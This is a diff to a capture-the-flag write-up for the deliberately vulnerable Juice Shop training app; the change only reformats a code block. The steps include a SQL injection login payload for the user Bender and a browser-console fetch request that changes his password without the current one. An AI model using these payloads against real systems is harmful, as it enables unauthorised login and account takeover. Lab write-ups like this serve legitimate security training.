@@ -4,14 +4,16 @@
 1. Login as Bender using SQL injection: `bender@juice-sh.op'--`
 2. Navigate to the password change page at `/#/privacy-security/change-password`
 3. Craft a GET request to change Bender's password without providing the current password:
-    - `fetch('https://ctf.juice.cyber.epitest.eu/rest/user/change-password?new=slurmCl4ssic&repeat=slurmCl4ssic', {
-  method: 'GET',
-  headers: {
-    'Authorization': `Bearer ${localStorage.getItem('token')}`
-  }
-})
-.then(r => r.json())
-.then(d => console.log(d))`
+    - ```
+      fetch('https://ctf.juice.cyber.epitest.eu/rest/user/change-password?new=slurmCl4ssic&repeat=slurmCl4ssic', {
+    method: 'GET',
+    headers: {
+      'Authorization': `Bearer ${localStorage.getItem('token')}`
+    }
+  })
+  .then(r => r.json())
+  .then(d => console.log(d))
+  ```
 4. Send the GET request via the browser console
 
 ### Techniques used
